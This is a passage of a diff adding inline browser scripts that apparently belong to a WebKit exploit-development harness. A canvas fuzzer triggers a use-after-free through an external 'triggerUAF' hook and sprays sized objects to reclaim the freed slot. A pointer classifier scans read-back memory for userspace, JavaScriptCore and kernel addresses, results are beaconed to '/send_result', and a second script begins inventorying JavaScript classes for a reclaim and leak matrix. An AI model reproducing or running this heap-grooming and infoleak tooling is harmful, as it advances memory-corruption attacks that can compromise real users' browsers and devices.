+    state.log.push(line); if (state.log.length > 200) state.log.shift();
+    try { if (window.appendTerm) appendTerm("[CVS] " + line, true); } catch(_){}
+    try { if (window.KLGuard && KLGuard.log) { KLGuard.log("[CVS] " + line); return; } } catch(_){}
+    try { console.log("[CVS] " + line); } catch(_){}
+  }
+  function beacon(line){ try { navigator.sendBeacon("/send_result", line); } catch(_){} }
+  function persist(){ try { if (window.localStorage) localStorage.setItem(KEY, JSON.stringify(state.results.slice(-200))); } catch(_){} }
+  function loadPersisted(){ try { if (window.localStorage) { var s = localStorage.getItem(KEY); if (s) state.results = JSON.parse(s) || []; } } catch(_){} }
+  loadPersisted();
+
+  // Gehaerteter Pointer-Filter (wie KL_CANARY classifyList): us/mh/gg/k/jsc/gbase/dl/d/p
+  function classifyList(lo, hi){
+    var a = [];
+    if (hi === 0x00007fff) a.push("us");
+    if (hi >= 0x7f00 && hi <= 0x7fff && (lo & 0xfff) === 0) a.push("mh");
+    if (hi === 0 && (lo === 0x00000002 || lo === 0x00006000)) a.push("gg");
+    if (hi === 0xffffffff && lo >= 0x80210000 && lo <= 0x85000000) a.push("k");
+    if (hi === 0x00000001) a.push("jsc");
+    if (hi === 0x00000008 && lo <= 0x40000000) a.push("gbase");
+    if ((hi >= 0x00000002 && hi <= 0x00000006) || (hi === 0x00000007 && lo === 0)) a.push("dl");
+    var top12 = (hi >>> 20) & 0xfff;
+    if ((top12 >= 0x300 && top12 <= 0x3ff) || (top12 >= 0x400 && top12 <= 0x40f) || top12 === 0x7ff) a.push("dbl");
+    var b0 = lo & 0xff;
+    if (lo === 0x000000ff || (b0 !== 0 && b0 === ((lo >>> 8) & 0xff) && b0 === ((lo >>> 16) & 0xff) && b0 === ((lo >>> 24) & 0xff))) a.push("px");
+    if (hi === 0 && lo !== 0) a.push("d");
+    if (a.length && (lo & 7) === 0) a.push("p");
+    return a;
+  }
+  var ADDR = { gbase: 1, k: 1, us: 1, mh: 1, jsc: 1, dl: 1, gg: 1 };
+  function scanBytes(u, tag){
+    var hits = [], i, k;
+    for (i = 0; i + 8 <= u.length; i += 4) {
+      var lo = 0, hi = 0;
+      for (k = 0; k < 4; k++) lo |= (u[i + k] & 255) << (8 * k);
+      for (k = 0; k < 4; k++) hi |= (u[i + 4 + k] & 255) << (8 * k);
+      lo = lo >>> 0; hi = hi >>> 0;
+      var list = classifyList(lo, hi), addr = false;
+      for (k = 0; k < list.length; k++) if (ADDR[list[k]]) addr = true;
+      if (addr && hits.length < 4) hits.push(list.join("") + "@" + i + ":0x" + ("00000000" + hi.toString(16)).slice(-8) + ("00000000" + lo.toString(16)).slice(-8));
+    }
+    if (hits.length) beacon("[CVS-PTR] " + tag + " hits=" + hits.join(","));
+    return hits.length;
+  }
+  function scanImageData(d, tag){ try { return scanBytes(new Uint8Array(d.data.buffer, d.data.byteOffset, d.data.byteLength), tag); } catch(_) { return 0; } }
+  function scanString(s, tag){ var a = new Uint8Array(s.length); for (var i = 0; i < s.length; i++) a[i] = s.charCodeAt(i) & 255; return scanBytes(a, tag); }
+
+  var CASES = [];
+  function add(id, name, cat, fn){ CASES.push({ id: id, name: name, cat: cat, fn: fn }); }
+  function cv(w, h){ var c = document.createElement("canvas"); c.width = w; c.height = h; return c; }
+  function cx(c, o){ try { return c.getContext("2d", o); } catch(_) { return c.getContext("2d"); } }
+  function tstr(fn){ try { var r = fn(); return "ok:" + String(r).slice(0, 40); } catch(e) { return "err:" + (e && e.name); } }
+
+  // ---- 1) lifecycle: ImageBitmap ----
+  add("ib_close_draw", "bm.close -> drawImage/pattern/transfer", "lifecycle", function(){
+    if (typeof createImageBitmap !== "function") return "skip:no-createImageBitmap";
+    var c = cv(4, 4), x = cx(c); x.fillStyle = "#f00"; x.fillRect(0, 0, 4, 4);
+    return createImageBitmap(c).then(function (bm) {
+      bm.close();
+      return tstr(function () { x.drawImage(bm, 0, 0); }) + " " + tstr(function () { x.createPattern(bm, "repeat"); }) + " " + tstr(function () { x.transferFromImageBitmap(bm); });
+    }, function (e) { return "reject:" + (e && e.name); });
+  });
+  add("ib_close_pattern", "bm.close -> createPattern", "lifecycle", function(){
+    if (typeof createImageBitmap !== "function") return "skip";
+    var c = cv(4, 4), x = cx(c);
+    return createImageBitmap(c).then(function (bm) { bm.close(); return tstr(function () { return x.createPattern(bm, "repeat"); }); });
+  });
+  add("ib_close_transfer", "bm.close -> transferFromImageBitmap", "lifecycle", function(){
+    if (typeof createImageBitmap !== "function") return "skip";
+    var c = cv(4, 4), x = cx(c);
+    return createImageBitmap(c).then(function (bm) { bm.close(); return tstr(function () { x.transferFromImageBitmap(bm); }); });
+  });
+  add("ib_clone_transfer", "structuredClone(bitmap)/transfer -> Quelle nutzen", "lifecycle", function(){
+    if (typeof createImageBitmap !== "function" || typeof structuredClone !== "function") return "skip";
+    var c = cv(4, 4), x = cx(c);
+    return createImageBitmap(c).then(function (bm) {
+      var out = [];
+      out.push(tstr(function () { var cl = structuredClone(bm); return cl && typeof cl.close; }));
+      out.push(tstr(function () { var cl2 = structuredClone(bm, { transfer: [bm] }); return cl2 && typeof cl2.close; }));
+      out.push(tstr(function () { x.drawImage(bm, 0, 0); }));
+      return out.join(" ");
+    });
+  });
+
+  // ---- 2) reentrancy: Argument-Coercion ----
+  add("draw_coerce", "drawImage(dx valueOf mutiert canvas)", "reentrancy", function(){
+    var c = cv(8, 8), x = cx(c), n = 0;
+    var v = { valueOf: function(){ n++; try { c.width = 0; } catch(_){} return 0; } };
+    var r = tstr(function () { x.drawImage(c, v, 0); });
+    return r + " coerced=" + n + " w=" + c.width;
+  });
+  add("pattern_coerce", "createPattern(repetition toString mutiert)", "reentrancy", function(){
+    var c = cv(8, 8), x = cx(c), n = 0;
+    var rep = { toString: function(){ n++; try { c.width = 0; } catch(_){} return "repeat"; } };
+    return tstr(function () { return x.createPattern(c, rep); }) + " coerced=" + n + " w=" + c.width;
+  });
+  add("getimagedata_getter", "getImageData(x valueOf)", "reentrancy", function(){
+    var c = cv(8, 8), x = cx(c), n = 0;
+    var v = { valueOf: function(){ n++; try { c.width = 4; } catch(_){} return 0; } };
+    return tstr(function () { return x.getImageData(v, 0, 2, 2).data.length; }) + " coerced=" + n;
+  });
+  add("putimagedata_getter", "putImageData(dirty valueOf)", "reentrancy", function(){
+    var c = cv(8, 8), x = cx(c), n = 0, d = null;
+    try { d = new ImageData(2, 2); } catch(_) { return "skip:no-ImageData"; }
+    var v = { valueOf: function(){ n++; try { c.width = 4; } catch(_){} return 0; } };
+    return tstr(function () { x.putImageData(d, 0, 0, v, v, v, v); }) + " coerced=" + n;
+  });
+  add("path_coerce", "arc/ellipse/bezier valueOf", "reentrancy", function(){
+    var x = cx(cv(8, 8)), n = 0;
+    var v = { valueOf: function(){ n++; try { x.canvas.width = (n % 2) ? 1 : 8; } catch(_){} return 1; } };
+    var out = [];
+    out.push(tstr(function () { x.arc(0, 0, v, 0, v); }));
+    out.push(tstr(function () { x.ellipse(0, 0, v, v, v, 0, v); }));
+    out.push(tstr(function () { x.bezierCurveTo(v, v, v, v, v, v); }));
+    out.push(tstr(function () { x.fillRect(v, v, v, v); }));
+    return out.join(" ") + " coerced=" + n;
+  });
+
+  // ---- 3) boundary ----
+  add("imagedata_boundary", "ImageData-Grenzen", "boundary", function(){
+    var out = [];
+    [[0, 0], [0, 1], [1, 0], [-1, -1], [NaN, NaN], [Infinity, 1]].forEach(function (d) {
+      out.push(d.join("x") + "=" + tstr(function () { return new ImageData(d[0], d[1]).data.length; }));
+    });
+    return out.join(" ");
+  });
+  add("imagedata_huge", "ImageData(100000,100000)", "boundary", function(){
+    return tstr(function () { return new ImageData(100000, 100000).data.length; });
+  });
+  add("getimagedata_bounds", "getImageData negativ/zero/huge", "boundary", function(){
+    var x = cx(cv(8, 8));
+    return tstr(function () { return x.getImageData(-1, -1, 4, 4).data.length; }) + " " +
+           tstr(function () { return x.getImageData(0, 0, 0, 0).data.length; }) + " " +
+           tstr(function () { return x.getImageData(0, 0, 1e9, 1e9).data.length; });
+  });
+  add("putimagedata_dirty", "putImageData dirty-Ecken", "boundary", function(){
+    var x = cx(cv(8, 8)), d = null;
+    try { d = new ImageData(4, 4); } catch(_) { return "skip:no-ImageData"; }
+    return tstr(function () { x.putImageData(d, 0, 0, -100, -100, 1000, 1000); }) + " " +
+           tstr(function () { x.putImageData(d, -5, -5, 0, 0, 1, 1); }) + " " +
+           tstr(function () { x.putImageData(d, 1, 1, 2, 2, -1, -1); });
+  });
+  add("canvas_widths", "canvas.width 0/32767/32768/-1/NaN", "boundary", function(){
+    var c = cv(8, 8), out = [];
+    [0, 32767, 32768, -1, NaN].forEach(function (w) { try { c.width = w; out.push(String(c.width)); } catch(e) { out.push("err:" + e.name); } });
+    return out.join(",");
+  });
+  add("createimagebitmap_zero", "createImageBitmap(0x0)", "boundary", function(){
+    if (typeof createImageBitmap !== "function") return "skip";
+    return createImageBitmap(cv(0, 0)).then(function (bm) { bm.close(); return "resolved"; }, function (e) { return "reject:" + (e && e.name); });
+  });
+
+  // ---- 4) type confusion ----
+  add("drawimage_types", "drawImage string/{}/null", "type", function(){
+    var x = cx(cv(4, 4));
+    return ["str", {}, null, undefined].map(function (val) { return tstr(function () { x.drawImage(val, 0, 0); }); }).join(" ");
+  });
+  add("pattern_as_image", "CanvasPattern als Bild-Arg", "type", function(){
+    var c = cv(4, 4), x = cx(c), p = null;
+    try { p = x.createPattern(c, "repeat"); } catch(_) { return "skip:no-pattern"; }
+    return tstr(function () { x.drawImage(p, 0, 0); }) + " " + tstr(function () { x.createPattern(p, "repeat"); });
+  });
+  add("path2d_as_bitmap", "Path2D als Bitmap-Arg", "type", function(){
+    var x = cx(cv(4, 4)), p = null;
+    try { p = new Path2D(); } catch(_) { return "skip:no-Path2D"; }
+    return tstr(function () { x.transferFromImageBitmap(p); }) + " " + tstr(function () { x.drawImage(p, 0, 0); });
+  });
+
+  // ---- 5) cross-object ----
+  add("path2d_addpath", "Path2D.addPath + canvas.width=0", "xobj", function(){
+    var x = cx(cv(8, 8)), a = new Path2D(), b = new Path2D();
+    for (var i = 0; i < 8; i++) { a.lineTo(i, i); b.moveTo(i, 8 - i); }
+    return tstr(function () { a.addPath(b); x.stroke(a); }) + " " + tstr(function () { x.canvas.width = 0; x.fill(a); });
+  });
+  add("pattern_canvas_resize", "createPattern(canvas) + width=0", "xobj", function(){
+    var c = cv(8, 8), x = cx(c), p = null;
+    try { p = x.createPattern(c, "repeat"); } catch(_) { return "skip"; }
+    c.width = 0;
+    return tstr(function () { x.fillStyle = p; x.fillRect(0, 0, 4, 4); }) + " w=" + c.width;
+  });
+  add("path2d_from_canvas", "new Path2D(canvas) + width=0", "xobj", function(){
+    var c = cv(8, 8); cx(c).fillRect(0, 0, 8, 8);
+    var p = null;
+    try { p = new Path2D(c); } catch(_) { return "skip:no-Path2D-canvas"; }
+    c.width = 0;
+    return tstr(function () { var x = cx(cv(8, 8)); x.stroke(p); });
+  });
+  add("structuredclone_dom", "structuredClone Canvas/Pattern/Path2D/Gradient", "xobj", function(){
+    if (typeof structuredClone !== "function") return "skip";
+    var c = cv(4, 4), x = cx(c), objs = { canvas: c, path: new Path2D(), grad: x.createLinearGradient(0, 0, 1, 1), pat: x.createPattern(c, "repeat") };
+    var out = [];
+    for (var k in objs) out.push(k + "=" + tstr(function () { return structuredClone(objs[k]); }));
+    return out.join(" ");
+  });
+
+  // ---- 6) reclaim-Kandidaten (nur Anlage/Nutzung, Kopplung mit UAF spaeter) ----
+  add("rc_path2d_40", "Path2D ~40 lineTo", "reclaim", function(){ var p = new Path2D(); for (var i = 0; i < 40; i++) p.lineTo(i, i); return "lines=40"; });
+  add("rc_gradient_stops", "Gradient 64 Stops", "reclaim", function(){ var g = cx(cv(1, 1)).createLinearGradient(0, 0, 1, 1); for (var i = 0; i < 64; i++) g.addColorStop(i / 64, "#000"); return "stops=64"; });
+  add("rc_imagedata_768", "ImageData(16,12) = 768 B", "reclaim", function(){ return "bytes=" + new ImageData(16, 12).data.length; });
+  add("rc_canvas_sizes", "HTMLCanvasElement-Groessen", "reclaim", function(){ [1, 16, 64, 256].forEach(function (n) { var c = cv(n, n); cx(c).fillRect(0, 0, n, n); }); return "sizes=4"; });
+
+  // ---- Read + gehaerteter Filter ----
+  add("read_scan_canvas", "getImageData/toDataURL + Filter", "boundary", function(){
+    var c = cv(16, 16), x = cx(c); x.fillStyle = "#123456"; x.fillRect(0, 0, 16, 16);
+    var d = x.getImageData(0, 0, 16, 16);
+    return "ptrHits=" + scanImageData(d, "getImageData") + " urlHits=" + scanString(c.toDataURL(), "toDataURL") + " ta=" + x.getTransform().a;
+  });
+
+  var CASES_TOTAL = CASES.length;
+
+  // ---- Klassen-/Groessen-Scanner (Matrix) ----
+  // Klassenquelle: window.bmallocClass der Harness (Modell, <=512 alles 512 - bekannt ungenau,
+  // NM-Findings "Harness-Modell bmallocClass(192)=512 ist falsch fuer TZone") fuer >512 plus
+  // die TZone-16-Vielfachen <=512. Detektion: Kandidaten-Bytes an jedem 8-Aligned-Offset als
+  // unterscheidbare NORMAL-Doubles fuellen; liest der Alias einen Marker, hat der Kandidat
+  // den Slot belegt. Nur fuer ab/string/imagedata/canvas-ctx kontrollierbar - path2d/gradient
+  // bleiben ehrlich "n/a".
+  var KEY_M = "kerlapse_canvas_classes";
+  var classState = { cursor: 0, rows: [], source: null };
+  function loadClassState(){ try { if (window.localStorage) { var s = localStorage.getItem(KEY_M); if (s) { var o = JSON.parse(s); classState.cursor = o.cursor || 0; classState.rows = o.rows || []; classState.source = o.source || null; } } } catch(_){} }
+  function saveClassState(){ try { if (window.localStorage) localStorage.setItem(KEY_M, JSON.stringify({ cursor: classState.cursor, rows: classState.rows.slice(-500), source: classState.source })); } catch(_){} }
+  loadClassState();
+  function bmClass(n){ try { if (typeof window.bmallocClass === "function") return window.bmallocClass(n); } catch(_){} return null; }
+  var CLASSES = null;
+  function classList(){
+    if (CLASSES) return CLASSES;
+    var set = {}, src = [], n;
+    for (n = 520; n <= 8192; n += 8) { var c = bmClass(n); if (c) set[c] = 1; }
+    if (Object.keys(set).length) src.push("harness-bmallocClass");
+    for (n = 16; n <= 512; n += 16) set[n] = 1;        // TZone rundet <=512 auf 16
+    src.push("tzone-16");
+    CLASSES = Object.keys(set).map(Number).sort(function (a, b) { return a - b; });
+    classState.source = src.join("+");
+    return CLASSES;
+  }
+  var CELL_TYPES = ["ab", "string", "imagedata", "path2d", "gradient", "canvas-ctx"];
+  function markerBits(v){
+    var f = new Float64Array(1), u = new Uint32Array(f.buffer);
+    f[0] = Number(v);
+    return [u[0] >>> 0, u[1] >>> 0];
+  }
+  function fillMarkerBytes(arr, base, stride){
+    // arr: Uint8Array, fuellt jeden 8-aligned Slot mit einem unterscheidbaren normalen Double
+    stride = stride || 1;
+    for (var o = 0; o + 8 <= arr.length; o += 8) {
+      var b = markerBits(base + (o / 8) * stride);
+      arr[o] = b[0] & 255; arr[o + 1] = (b[0] >>> 8) & 255; arr[o + 2] = (b[0] >>> 16) & 255; arr[o + 3] = (b[0] >>> 24) & 255;
+      arr[o + 4] = b[1] & 255; arr[o + 5] = (b[1] >>> 8) & 255; arr[o + 6] = (b[1] >>> 16) & 255; arr[o + 7] = (b[1] >>> 24) & 255;
+    }
+  }
+  function makeSized(cls, type, base){
+    var keep = null, size = -1, err = null;
+    try {
+      if (type === "ab") { var ab = new ArrayBuffer(cls); fillMarkerBytes(new Uint8Array(ab), base, 1); keep = ab; size = cls; }
+      else if (type === "string") {
+        var len = Math.max(8, cls - 17), a = [];
+        var pat = markerBits(base + 1.5);
+        for (var i = 0; i < len; i++) { var by = (i % 8 < 4) ? ((pat[0] >>> (8 * (i % 4))) & 255) : ((pat[1] >>> (8 * (i % 4))) & 255); a.push(by); }
+        var s = String.fromCharCode.apply(null, a);
+        try { s.charCodeAt(len - 1); } catch(_){}
+        keep = s; size = 16 + len + 1;
+      } else if (type === "imagedata") {
+        if (typeof ImageData !== "function") return { err: "no-ImageData", size: -1, keep: null };
+        var w = Math.max(1, Math.floor(cls / 4)), d = new ImageData(w, 1);
+        fillMarkerBytes(new Uint8Array(d.data.buffer, d.data.byteOffset, d.data.byteLength), base + 2.5, 1);
+        keep = d; size = d.data.length;
+      } else if (type === "path2d") {
+        var p = new Path2D(), pts = Math.max(1, Math.floor(cls / 16));
+        for (var k = 0; k < pts; k++) p.lineTo(k % 7, k % 5);
+        keep = p; size = pts * 16;
+      } else if (type === "gradient") {
+        var g = cx(cv(1, 1)).createLinearGradient(0, 0, 1, 1), st = Math.max(1, Math.floor(cls / 24));
+        for (k = 0; k < st; k++) g.addColorStop(k / st, "#000");
+        keep = g; size = st * 24;
+      } else if (type === "canvas-ctx") {
+        var cc = cv(1, 1), xx = cx(cc);
+        if (!xx) return { err: "no-ctx", size: -1, keep: null };
+        try { xx.lineWidth = base + 3.5; } catch(_){}
+        keep = [xx, cc]; size = 768;
+      }
+    } catch(e) { err = e && e.name; }
+    return { keep: keep, size: size, err: err };
+  }
+  function markerIndex(lw, base){
+    if (typeof lw !== "number" || !isFinite(lw)) return -1;
+    var r = Math.round(lw - base);
+    return (r >= 0 && r < 200 && Math.abs(lw - (base + r)) < 0.01) ? r : -1;
+  }
+  function scanCell(cls, type, cellIdx){
+    var base = 10000 + cellIdx * 100;
+    var row = { cls: cls, obj: type, size: -1, reclaim: "n/a", marker: "-" };
+    try { if (window.KLT) window.KLT.stage("cvs:class:" + cls + ":" + type); } catch(_){}
+    var made = makeSized(cls, type, base);
+    if (made.err || !made.keep) {
+      row.marker = "make:" + (made.err || "null");
+      classState.rows.push(row); saveClassState();
+      beacon("[CVS-CLASS] cls=" + cls + " obj=" + type + " size=-1 reclaim=n/a marker=" + row.marker);
+      return;
+    }
+    row.size = made.size;
+    beacon("[CVS-CLASS] cls=" + cls + " obj=" + type + " size=" + row.size + " reclaim=pending marker=-");
+    var alias = null;
+    try { KL_V9_FIX.reset(); KL_V9_FIX.triggerUAF(); alias = window.alias; } catch(_){}
+    if (!alias) {
+      row.reclaim = "n/a"; row.marker = "no-alias";
+      classState.rows.push(row); saveClassState();
+      beacon("[CVS-CLASS] cls=" + cls + " obj=" + type + " size=" + row.size + " reclaim=n/a marker=no-alias");
+      return;
+    }
+    var sprayN = (cls > 2048) ? 16 : 64, spray = [];
+    for (var i = 0; i < sprayN; i++) { var m = makeSized(cls, type, base + i); if (m && m.keep) spray.push(m.keep); }
+    try {
+      var lw = alias.lineWidth;
+      var mi = markerIndex(lw, base);
+      row.marker = String(lw).slice(0, 18) + (mi >= 0 ? " idx=" + mi : "");
+      row.reclaim = (mi >= 0) ? "yes" : "no";
+      if (mi >= 0) beacon("[CVS-CLASS] RECLAIM cls=" + cls + " obj=" + type + " markerIdx=" + mi);
+    } catch(e) {
+      row.marker = "read:" + (e && e.name);
+      row.reclaim = "n/a";
+    }
+    classState.rows.push(row); saveClassState();
+    beacon("[CVS-CLASS] cls=" + cls + " obj=" + type + " size=" + row.size + " reclaim=" + row.reclaim + " marker=" + row.marker);
+  }
+  function scanMany(sizeList, tag, maxCells){
+    if (!window.KL_V9_FIX || typeof window.KL_V9_FIX.triggerUAF !== "function") return { err: "no KL_V9_FIX" };
+    if (state.running) return { err: "already running" };
+    var cells = [], i, t;
+    for (i = 0; i < sizeList.length; i++) for (t = 0; t < CELL_TYPES.length; t++) cells.push([sizeList[i], CELL_TYPES[t]]);
+    var cap = (typeof maxCells === "number" && maxCells > 0) ? maxCells : 24;
+    var ran = 0;
+    for (i = 0; i < cells.length && ran < cap; i++) {
+      var idx = i;
+      if (idx < classState.cursor) continue;
+      classState.cursor = idx + 1; saveClassState();
+      scanCell(cells[i][0], cells[i][1], idx);
+      ran++;
+    }
+    var sum = { source: classState.source, classes: sizeList.length, cells: cells.length, ran: ran, cursor: classState.cursor, rows: classState.rows.length, yes: 0 };
+    for (i = 0; i < classState.rows.length; i++) if (classState.rows[i].reclaim === "yes") sum.yes++;
+    beacon("[CVS-CLASS] SUMMARY tag=" + tag + " " + JSON.stringify(sum));
+    return sum;
+  }
+  function scanClasses(o){ o = o || {}; return scanMany(classList(), "classes", o.maxCells); }
+  function scanSizes(from, to, step, o){
+    o = o || {};
+    var a = [], s;
+    from = Number(from) || 64; to = Number(to) || 1024; step = Number(step) || 64;
+    for (s = from; s <= to && a.length < 64; s += step) a.push(s);
+    return scanMany(a, "sizes", o.maxCells);
+  }
+
+  function strErr(e){ return String((e && e.name) || "Error") + ":" + String((e && e.message) || e).slice(0, 60); }
+  function classifyErr(e){
+    var n = String((e && e.name) || "Error"), m = String((e && e.message) || e);
+    if (n === "RangeError" && /memory/i.test(m)) return "OOM";
+    if (/out of memory/i.test(m)) return "OOM";
+    return "EXCEPTION";
+  }
+  function finalize(entry, status, detail){
+    entry.status = status; entry.detail = detail || null; entry.done = Date.now();
+    state.results.push(entry); persist();
+    beacon("[CVS-END] id=" + entry.id + " status=" + status + (detail ? " detail=" + detail : ""));
+    state.current = null;
+    if (status === "HANG" || status === "OOM") { state.ready = false; state.running = false; log("STOP-ON-CRASH " + entry.id + " status=" + status); return; }
+    setTimeout(next, 0);
+  }
+  function runCase(c){
+    if (!state.ready) { state.running = false; return; }
+    state.current = c.id;
+    beacon("[CVS-START] id=" + c.id + " name=" + c.name + " category=" + c.cat);
+    var entry = { id: c.id, name: c.name, cat: c.cat, ts: Date.now(), status: "PENDING", detail: null };
+    var finished = false;
+    var timer = setTimeout(function(){ if (finished) return; finished = true; finalize(entry, "HANG", "no-end-30s"); }, 30000);
+    function settle(status, detail){ if (finished) return; finished = true; try { clearTimeout(timer); } catch(_){} finalize(entry, status, detail); }
+    try {
+      var r = c.fn();
+      if (r && typeof r.then === "function") r.then(function (v) { settle("RETURNED", v === undefined ? null : String(v).slice(0, 80)); },
+                                                  function (e) { settle(classifyErr(e), strErr(e)); });
+      else settle("RETURNED", r === undefined ? null : String(r).slice(0, 80));
+    } catch(e) { settle(classifyErr(e), strErr(e)); }
+  }
+  function next(){
+    if (!state.running || !state.ready) { state.running = false; return; }
+    var c = state.queue.shift();
+    if (!c) { state.running = false; beacon("[CVS-DONE] n=" + state.results.length + " cases=" + CASES_TOTAL); return; }
+    runCase(c);
+  }
+  function run(o){
+    o = o || {};
+    if (state.running) return { err: "already running" };
+    state.running = true; state.ready = true;
+    state.queue = o.only ? CASES.filter(function (c) { return c.id === o.only; }) : CASES.slice();
+    beacon("[CVS-BOOT] cases=" + state.queue.length + " persisted=" + state.results.length);
+    next();
+    return { started: true, cases: state.queue.length };
+  }
+  function runOne(id){
+    if (state.running) return { err: "already running" };
+    var c = null;
+    for (var i = 0; i < CASES.length; i++) if (CASES[i].id === id) c = CASES[i];
+    if (!c) return { err: "unknown case " + id };
+    state.running = true; state.ready = true; state.queue = [c];
+    next();
+    return { started: true, id: id };
+  }
+
+  window.KLCanvasScanner = { version: VERSION, run: run, runOne: runOne,
+    list: function(){ return CASES.map(function (c) { return { id: c.id, name: c.name, cat: c.cat }; }); },
+    results: function(){ return state.results; }, status: function(){ return { running: state.running, ready: state.ready, current: state.current, results: state.results.length, cases: CASES_TOTAL, logTail: state.log.slice(-6) }; } };
+  try {
+    window.Registry = window.Registry || {};
+    window.Registry.canvas_scan_run = function(o){ return run(o); };
+    window.Registry.canvas_scan_classes = function(o){ return scanClasses(o); };
+    window.Registry.canvas_scan_sizes = function(from, to, step, o){ return scanSizes(from, to, step, o); };
+    window.Registry.canvas_scan_case = function(id){ return runOne(id); };
+    window.Registry.canvas_scan_list = function(){ return window.KLCanvasScanner.list(); };
+    window.Registry.canvas_scan_results = function(){ return state.results; };
+  } catch(_){}
+  log("CVS loaded cases=" + CASES_TOTAL);
+})();
+</script>
+<!-- KL_CANVAS_SCANNER_END -->
+
+<!-- KL_CLASS_SCANNER_START -->
+<!-- Copyright KernelKatio -->
+<script>
+// KLCLSSCAN - 4-Phasen-Klassenscanner: Inventar, Groessen-Ladder, Reclaim-Matrix, Leak-Scan.
+// Beacons [CLASS-SCAN-START]/[CLASS-SCAN-END], Stop-on-Crash (Page-Tod = START ohne END, KLT),
+// Cursor-Persistenz, kein location.reload(), keine Fake-Success-Werte.
+(function(){
+  if (window.KLClassScanner) return;
+  var VERSION = "v1";
+  var K_INV = "class_inventory_1422", K_SZ = "size_class_map_1422", K_RC = "reclaim_matrix_1422",
+      K_LK = "leak_candidates_1422", K_CUR = "class_scan_cursor";
+  var state = { running: false, ready: true, phase: 0, current: null, log: [], inv: {}, sizes: {}, matrix: {}, leaks: {} };
+  function log(m){
+    var line = String(m);
+    state.log.push(line); if (state.log.length > 200) state.log.shift();
+    try { if (window.appendTerm) appendTerm("[CLS] " + line, true); } catch(_){}
+    try { if (window.KLGuard && KLGuard.log) { KLGuard.log("[CLS] " + line); return; } } catch(_){}
+    try { console.log("[CLS] " + line); } catch(_){}
+  }
+  function beacon(line){ try { navigator.sendBeacon("/send_result", line); } catch(_){} }
+  function rd(k, d){ try { var s = window.localStorage && localStorage.getItem(k); return s ? JSON.parse(s) : d; } catch(_) { return d; } }
+  function wr(k, v){ try { if (window.localStorage) localStorage.setItem(k, JSON.stringify(v)); } catch(_){} }
+  function loadAll(){ state.inv = rd(K_INV, {}); state.sizes = rd(K_SZ, {}); state.matrix = rd(K_RC, {}); state.leaks = rd(K_LK, {}); }
+  function getCursor(){ var c = rd(K_CUR, null); return (c && typeof c.phase === "number") ? c : { phase: 1, idx: 0, n: 100 }; }
+  function setCursor(c){ wr(K_CUR, c); }
+  loadAll();
+  function scanBeacon(ph, id, cls, status, detail){
+    if (status === "START") beacon("[CLASS-SCAN-START] phase=" + ph + " case=" + id + " class=" + cls);
+    else beacon("[CLASS-SCAN-END] phase=" + ph + " case=" + id + " class=" + cls + " status=" + status + (detail ? " detail=" + detail : ""));
+  }
+
+  // ---- Phase 1: JS-Klassen-Inventar ----
+  var CURATED = {};
+  (function(){
+    var g = {
+      DataContainer: ["Array", "Object", "Map", "Set", "WeakMap", "WeakSet", "WeakRef", "FinalizationRegistry", "Promise"],
+      TypedArray: ["Uint8Array", "Uint16Array", "Uint32Array", "Int8Array", "Int16Array", "Int32Array", "Float32Array", "Float64Array", "BigInt64Array", "BigUint64Array", "DataView"],
+      Buffer: ["ArrayBuffer", "SharedArrayBuffer"],
+      String: ["String", "RegExp", "Symbol"],
+      Canvas: ["HTMLCanvasElement", "CanvasRenderingContext2D", "ImageBitmap", "ImageData", "Path2D", "CanvasPattern", "CanvasGradient", "OffscreenCanvas", "ImageBitmapRenderingContext"],
+      DOM: ["HTMLDivElement", "HTMLSpanElement", "HTMLInputElement", "HTMLTextAreaElement", "Text", "Comment", "DocumentFragment", "Document", "Window", "CSSStyleDeclaration", "FontFace", "FontFaceSet", "DOMParser", "XMLSerializer", "NodeList", "HTMLCollection"],
+      Event: ["Event", "CustomEvent", "MouseEvent", "KeyboardEvent", "MessageEvent", "ErrorEvent", "PromiseRejectionEvent"],
+      Stream: ["ReadableStream", "WritableStream", "TransformStream", "CompressionStream", "DecompressionStream"],
+      Crypto: ["CryptoKey", "SubtleCrypto"],
+      Other: ["Blob", "File", "URL", "Headers", "Request", "Response", "TextEncoder", "TextDecoder", "DOMMatrix", "DOMRect", "DOMPoint", "TextMetrics", "AbortController", "AbortSignal", "BroadcastChannel", "MessageChannel", "MessagePort", "Worker", "ResizeObserver", "IntersectionObserver", "MutationObserver", "PerformanceObserver", "Image"]
+    };
+    for (var cat in g) for (var i = 0; i < g[cat].length; i++) CURATED[g[cat][i]] = cat;
+  })();
+  var NO_INSTANTIATE = { Worker: 1, SharedWorker: 1, WebSocket: 1, EventSource: 1, XMLHttpRequest: 1, RTCPeerConnection: 1, Notification: 1, AudioContext: 1, MediaRecorder: 1 };
+  function makeMinimal(ctor, name){
+    if (NO_INSTANTIATE[name]) return null;
+    var special = {
+      ArrayBuffer: [8], SharedArrayBuffer: [8], DataView: [new ArrayBuffer(8)],
+      Uint8Array: [8], Uint16Array: [8], Uint32Array: [8], Int8Array: [8], Int16Array: [8], Int32Array: [8],
+      Float32Array: [8], Float64Array: [8], BigInt64Array: [8], BigUint64Array: [8],
+      ImageData: [1, 1], FontFace: ["a", "local(Arial)"], FontFaceSet: [[]],
+      DOMParser: [], XMLSerializer: [], Blob: [[]], File: [["a"], "a.txt"], URL: ["https://x/", "https://x/"],
+      Headers: [], Request: ["data:text/plain,"], Response: [], TextEncoder: [], TextDecoder: [],
+      AbortController: [], AbortSignal: [], MessageChannel: [], BroadcastChannel: ["cls"],
+      ResizeObserver: [function(){}], IntersectionObserver: [function(){}], MutationObserver: [function(){}],
+      PerformanceObserver: [function(){}], DOMMatrix: [], DOMRect: [], DOMPoint: [], TextMetrics: []
+    };
+    if (special[name]) return new ctor.apply(null, special[name]);
+    return new ctor();
+  }
+  function phase1(maxIter){
+    var names = [], seen = {}, i;
+    try { var props = Object.getOwnPropertyNames(window); for (i = 0; i < props.length; i++) if (!seen[props[i]]) { seen[props[i]] = 1; names.push(props[i]); } } catch(_){}
+    Object.keys(CURATED).forEach(function(n){ if (!seen[n]) { seen[n] = 1; names.push(n); } });
+    var c = getCursor(); if (c.phase !== 1) c = { phase: 1, idx: 0 };
+    var done = 0;
+    for (; c.idx < names.length && done < maxIter; c.idx++) {
+      var name = names[c.idx];
+      var entry = { className: name, category: CURATED[name] || "window", hasConstructor: false, canInstantiate: false, prototypeChain: [], notes: null };
+      var ctor = null; try { ctor = window[name]; } catch(_){}
+      if (typeof ctor === "function" && ctor.prototype) {
+        entry.hasConstructor = true;
+        try {
+          var proto = ctor.prototype, chain = [], guard = 0;
